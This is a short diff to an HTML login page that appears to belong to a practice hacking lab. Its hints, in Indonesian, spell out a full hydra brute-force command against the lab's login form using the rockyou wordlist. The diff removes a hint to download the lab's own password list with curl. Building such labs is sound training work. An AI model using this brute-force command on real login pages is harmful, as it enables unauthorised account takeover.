@@ -69,8 +69,6 @@ HTML_LOGIN = """
         <li><strong>Brute-force:</strong> setelah user sah ditemukan, jalankan hydra dengan wordlist rockyou
           (butuh beberapa puluh percobaan):
           <code>hydra -l hr.director -P /usr/share/wordlists/rockyou.txt &lt;IP-TARGET&gt; -s 8003 http-post-form "/login:username=^USER^&amp;password=^PASS^:Login gagal"</code></li>
-        <li><strong>Belum punya rockyou?</strong> Ambil wordlist bawaan lab dari target:
-          <code>curl -O http://&lt;IP-TARGET&gt;:8003/wordlists/passwords.txt</code></li>
       </ul>
     </div>
   </div>
